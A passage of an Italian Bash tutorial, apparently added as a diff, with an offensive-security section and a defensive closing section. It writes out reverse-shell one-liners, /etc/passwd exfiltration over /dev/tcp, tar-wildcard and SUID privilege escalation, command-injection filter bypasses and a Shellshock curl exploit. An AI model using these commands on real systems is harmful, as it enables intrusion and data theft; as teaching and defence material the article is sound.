ODkiIHdpZHRoPSIzMDkuODE4IiBoZWlnaHQ9IjU4IiByeD0iNiIgZmlsbD0iIzAwMDAwMCIvPgogIDx0ZXh0IHg9IjI4MCIgeT0iMTExIiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjE4IiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmYwMTAzIj4xLiBBcHJlIHVuYSBjb25uZXNzaW9uZSB2ZXJzbzwvdGV4dD4KICA8dGV4dCB4PSIyODAiIHk9IjEzNCIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmMDEwMyI+bCdhdHRhY2NhbnRlPC90ZXh0PgogIDxsaW5lIHgxPSI0MTQiIHkxPSIxNjEiIHgyPSIxNTAiIHkyPSIxNjEiIHN0cm9rZT0iI2ZmMDEwMyIgc3Ryb2tlLXdpZHRoPSIzIiBtYXJrZXItZW5kPSJ1cmwoI2Fycm93UmVkKSIvPgogIDxyZWN0IHg9Ijk1LjYyMyIgeT0iMTg1IiB3aWR0aD0iMzY4Ljc1NCIgaGVpZ2h0PSIzNSIgcng9IjYiIGZpbGw9IiMwMDAwMDAiLz4KICA8dGV4dCB4PSIyODAiIHk9IjIwNyIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjYwMCIgZmlsbD0iI2ZmZmZmZiI+Mi4gTWFuZGEgdW4gY29tYW5kbywgcGVyIGVzZW1waW8gaWQ8L3RleHQ+CiAgPGxpbmUgeDE9IjE0NiIgeTE9IjIzNCIgeDI9IjQxMCIgeTI9IjIzNCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjMiIG1hcmtlci1lbmQ9InVybCgjYXJyb3cpIi8+CiAgPHJlY3QgeD0iMTU1LjkwNyIgeT0iMjU4IiB3aWR0aD0iMjQ4LjE4NiIgaGVpZ2h0PSIzNSIgcng9IjYiIGZpbGw9IiMwMDAwMDAiLz4KICA8dGV4dCB4PSIyODAiIHk9IjI4MCIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjYwMCIgZmlsbD0iI2ZmZmZmZiI+My4gUmVzdGl0dWlzY2UgaWwgcmlzdWx0YXRvPC90ZXh0PgogIDxsaW5lIHgxPSI0MTQiIHkxPSIzMDciIHgyPSIxNTAiIHkyPSIzMDciIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIzIiBtYXJrZXItZW5kPSJ1cmwoI2Fycm93KSIvPgogIDxyZWN0IHg9IjIwIiB5PSIyNCIgd2lkdGg9IjI1MiIgaGVpZ2h0PSI1MSIgcng9IjgiIGZpbGw9IiMwMDAwMDAiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIyIi8+CiAgPHRleHQgeD0iMTQ2IiB5PSI1Ni41IiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjIwIiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmZmZmZmIj5BdHRhY2NhbnRlPC90ZXh0PgogIDxyZWN0IHg9IjI4OCIgeT0iMjQiIHdpZHRoPSIyNTIiIGhlaWdodD0iNTEiIHJ4PSI4IiBmaWxsPSIjMDAwMDAwIiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMiIvPgogIDx0ZXh0IHg9IjQxNCIgeT0iNTYuNSIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIyMCIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiI+U2VydmVyIGNvbHBpdG88L3RleHQ+Cjwvc3ZnPgo=)
+
+Prima mettiti in ascolto, poi esegui la seconda riga sul bersaglio:
+
+```bash
+# Sulla tua macchina
+nc -lvnp <PORTA>
+
+# Sul bersaglio
+bash -c 'bash -i >& /dev/tcp/<IP>/<PORTA> 0>&1'
+```
+
+```text
+Listening on 0.0.0.0 4444
+Connection received on 127.0.0.1 38740
+bash: no job control in this shell
+prova@vm:~$ id
+uid=30033(prova) gid=30033(prova) groups=30033(prova)
+```
+
+`/dev/tcp` non è un file: è Bash che, davanti a quel percorso, apre una connessione. `>&` manda lì risultati ed errori, `0>&1` prende da lì i comandi. Il `bash -c` esterno serve perché spesso il comando viene letto da `sh`, che risponde così:
+
+```text
+sh: 1: cannot create /dev/tcp/127.0.0.1/8099: Directory nonexistent
+```
+
+Se Bash non c'è ma c'è `nc`, usa una pipe con nome:
+
+```bash
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <IP> <PORTA> >/tmp/f
+```
+
+Se non arriva niente, prova una porta che di solito può uscire, come 443 o 80.
+
+### Rendere stabile la shell (TTY)
+
+La shell appena ricevuta è scomoda: Ctrl+C la chiude, `su` a volte si rifiuta di partire e le frecce non vanno. Le manca una **TTY**, cioè un terminale vero. Gliela dai così:
+
+1. Sul bersaglio: `python3 -c 'import pty; pty.spawn("/bin/bash")'`. Senza Python: `script /dev/null -qc /bin/bash`.
+2. Premi Ctrl+Z per mettere la shell in pausa e tornare sulla tua macchina.
+3. Sulla tua macchina: `stty raw -echo; fg`. Premi Invio.
+4. Sul bersaglio: `export TERM=xterm-256color`, poi `stty rows <RIGHE> columns <COLONNE>` con i numeri che `stty size` ti dà in un altro tuo terminale.
+
+### Porte e file senza installare niente
+
+Sul bersaglio Nmap di solito manca. Bash sa già provare una porta e spedire un file:
+
+```bash
+# Porte aperte su una macchina interna
+for p in 22 80 443 445 3306 8080; do
+  timeout 1 bash -c "echo > /dev/tcp/<IP>/$p" 2>/dev/null && echo "$p open"
+done
+
+# Sulla tua macchina: ricevi
+nc -lvnp <PORTA> > loot.txt
+
+# Sul bersaglio: spedisci
+cat /etc/passwd > /dev/tcp/<IP>/<PORTA>
+```
+
+Il trasferimento viaggia in chiaro. In un test vero i dati del cliente si copiano solo se il contratto lo prevede, e cifrati.
+
+### Che cosa cercare appena entri
+
+Tre controlli veloci, prima di lanciare strumenti rumorosi:
+
+```bash
+# Password scritte sulla riga di comando
+grep -Ein "pass|-p|ssh |token|key" ~/.bash_history
+
+# Script che puoi modificare
+find / -type f -name "*.sh" -writable 2>/dev/null
+
+# Che cosa puoi lanciare come root
+sudo -l
+find / -perm -4000 -type f 2>/dev/null
+```
+
+La cronologia è spesso la via più corta. Nel nostro esempio di laboratorio:
+
+```text
+2:mysql -u root -pEstate2024 clienti
+3:ssh deploy@10.0.0.7
+```
+
+Una password e un altro server da provare. Per una ricerca completa passa all'[enumerazione Linux](/articoli/linux-enumeration/) o a [LinPEAS](/articoli/linux-privesc/).
+
+### Da script sbagliato a root
+
+Quando root lancia uno script, da `sudo` o da un [cron job](/articoli/crontab/), ogni errore dentro quello script è una possibile scalata. Leggilo cercando questi sei. Li abbiamo provati tutti su Bash 5.2:
+
+| Che cosa trovi | Che cosa ci fai |
+| --- | --- |
+| `[[ $SECRET == $input ]]` senza virgolette | Scrivi `*` come password ed entri |
+| `eval` con un valore tuo | Aggiungi `; id` e viene eseguito |
+| `[[ "$n" -eq 0 ]]` con un valore tuo | `a[$(id >&2)]` esegue `id` |
+| Un comando senza percorso intero | Metti il tuo in una cartella che viene prima nel `PATH` |
+| `tar czf backup.tgz *` in una cartella dove scrivi | Crei file con nomi che `tar` legge come opzioni |
+| Uno script che puoi modificare | Aggiungi una riga e aspetti |
+
+Il primo merita attenzione, perché sembra codice corretto:
+
+```bash
+#!/bin/bash
+read -rsp "Password: " input; echo
+if [[ $SECRET == $input ]]; then
+  echo "access granted"
+fi
+```
+
+Dentro `[[ ]]`, quello che sta a destra di `==` senza virgolette è un modello, e `*` vuol dire «qualunque cosa». Con `*` siamo entrati. C'è di peggio: `S*` passa e `A*` no, quindi provando una lettera alla volta ricavi la password intera. La cura sono due virgolette: `"$input"`.
+
+Per la wildcard di `tar`, dalla cartella dove root farà la copia:
+
+```bash
+echo 'id > /tmp/proof.txt' > run.sh
+echo > '--checkpoint=1'
+echo > '--checkpoint-action=exec=bash run.sh'
+```
+
+Bash sostituisce `*` con i nomi dei file, e `tar` scambia due di quei nomi per opzioni. Se lo script usa `./*` il trucco non funziona. Le altre strade sono nella guida alla [privilege escalation su Linux](/articoli/windows/).
+
+### Bash con SUID e sudo
+
+**SUID** è un permesso che fa girare un programma con i diritti del suo proprietario. Se `bash` lo ha ed è di root, basta questo:
+
+```bash
+# Bash con SUID
+bash -p
+
+# Bash permesso da sudo
+sudo bash
+```
+
+```text
+uid=30033(prova) gid=30033(prova) euid=0(root) groups=30033(prova)
+```
+
+Conta `euid=0`: agisci come root. Senza `-p` Bash rinuncia da solo a quei diritti e resti l'utente di prima. È l'errore tipico di chi trova il file giusto e pensa che non funzioni. Per gli altri programmi sfruttabili c'è [GTFOBins](/articoli/gtfobins/).
+
+### Passare i filtri di una command injection
+
+Se un sito passa il tuo testo a una shell ma blocca gli spazi o certe parole, Bash accetta molte forme dello stesso comando:
+
+```bash
+cat${IFS}/etc/passwd
+{cat,/etc/passwd}
+cat</etc/passwd
+c'a't /etc/passwd
+w\ho\ami
+echo <BASE64> | base64 -d | bash
+```
+
+`${IFS}` contiene lo spazio, le virgolette e le barre spariscono prima dell'esecuzione. Per chi difende la lezione è chiara: un elenco di parole vietate non basta. Il testo dell'utente non deve arrivare a una shell.
+
+### Uscire da una shell ristretta (rbash)
+
+`rbash` è Bash con dei divieti: niente `cd`, niente `/` nei nomi dei comandi, niente redirezioni. Guarda che cosa ti resta con `compgen -c` e `echo $PATH`. Se tra i comandi permessi c'è un'altra shell, i divieti finiscono lì:
+
+```bash
+bash
+
+# Direttamente all'accesso SSH
+ssh user@<IP> -t "bash --noprofile"
+```
+
+Vale lo stesso per i programmi che aprono una shell al loro interno, come `vim` o `less`.
+
+### Shellshock (CVE-2014-6271)
+
+Fino alla versione 4.3, Bash eseguiva i comandi nascosti in coda a una variabile d'ambiente. Bastava una pagina web CGI (vecchio modo di far rispondere uno script a un sito) per comandare il server. Oggi lo trovi in apparati mai aggiornati e nelle CTF.
+
+```bash
+# Controllo sulla macchina: se stampa VULNERABLE, lo è
+env x='() { :;}; echo VULNERABLE' bash -c 'echo test'
+
+# Controllo da remoto
+nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status.sh <IP>
+
+# Esecuzione di un comando
+curl -H 'User-Agent: () { :; }; echo; /usr/bin/id' http://<IP>/cgi-bin/status.sh
+```
+
+Su una versione attuale il primo comando stampa solo `test`.
+
+## Difendersi: script sicuri e controlli
+
+Quasi tutti gli attacchi qui sopra partono da uno script scritto in fretta. Per quelli che girano come root:
+
+- **Virgolette intorno a ogni variabile**, anche a destra di `==`.
+- **Niente `eval`** con valori che arrivano da fuori.
+- **Controlla i numeri** prima di usarli: `case "$n" in ""|*[!0-9]*) exit 1;; esac`.
+- **Percorsi interi** per i comandi, oppure `PATH=/usr/bin:/bin` nelle prime righe.
+- **`./*` al posto di `*`** quando passi file a un comando.
+- **Permessi**: script e cartella devono essere di root e modificabili solo da root.
+- **Password fuori dagli script** e dalla riga di comando, dove finiscono nella cronologia e nell'elenco dei processi.
+
+Cerca anche i file SUID che non riconosci: una copia di `bash` con quel permesso è una porta lasciata aperta. Guarda poi `~/.bashrc`: una riga aggiunta lì riparte a ogni nuova shell interattiva, ed è un modo semplice per restare dentro.
+
+### Che cosa guardare nei log
+
+La cronologia di Bash non è una prova. L'utente può spegnerla o cancellarla, e con `HISTCONTROL=ignorespace` basta uno spazio davanti al comando per non lasciare traccia. Serve qualcosa che l'utente non controlla, come `auditd`. Questa regola registra ogni programma lanciato dall'utente del server web (33 su Debian e Ubuntu):
+
+```bash
+sudo auditctl -a always,exit -F arch=b64 -S execve -F uid=33 -k web
+sudo ausearch -k web -i
+```
+
+- **Una shell avviata dal server web**: `www-data` che lancia `bash` o `sh` va spiegato subito.
+- **Bash con una connessione aperta verso l'esterno**: di norma non ne apre. È il segno di una reverse shell.
+- **`base64 -d` seguito da `bash`**: qualcuno sta nascondendo un comando.
+
+Blocca anche le connessioni in uscita che al server non servono. È la misura che ferma più reverse shell con meno lavoro.
+
+## Domande frequenti su Bash
+
+### Bash è un linguaggio di programmazione?
+
+È una shell con un linguaggio di scripting dentro: ha variabili, condizioni, cicli e funzioni. È perfetto per mettere in fila altri programmi. Per calcoli complessi o dati strutturati conviene Python.
+
+### Che differenza c'è tra shell e Bash?
+
+Shell è la categoria, Bash è un modello. Anche Zsh, Fish e `sh` sono shell.
+
+### Che cosa significa -f in un if di Bash?
+
+Controlla che il percorso esista e sia un file normale. `if [ -f /etc/passwd ]` è vero, con `/etc` è falso perché è una cartella: per quella si usa `-d`.
+
+### Come apro Bash in un container Docker?
+
+Con `docker exec -it <CONTAINER> bash`. Se risponde che `bash` non esiste, l'immagine è ridotta: usa `docker exec -it <CONTAINER> sh`.
+
+### Come creo un alias in Bash?
+
+Scrivi `alias ll='ls -la'`. Vale fino a quando chiudi il terminale. Per tenerlo, aggiungi la stessa riga in fondo a `~/.bashrc` e apri un terminale nuovo.
+
+### Come torno a Bash se uso Zsh?
+
+Per provare scrivi `bash`, e con `exit` torni indietro. Per cambiare shell in modo stabile usa `chsh -s /bin/bash`, poi esci e rientra.
+
+## Fonti
+
+- [bash(1) - Linux manual page](https://man7.org/linux/man-pages/man1/bash.1.html)
+- [Install WSL - Microsoft Learn](https://learn.microsoft.com/en-us/windows/wsl/install)
+- [Command and Scripting Interpreter: Unix Shell, T1059.004 - MITRE ATT&CK](https://attack.mitre.org/techniques/T1059/004/)
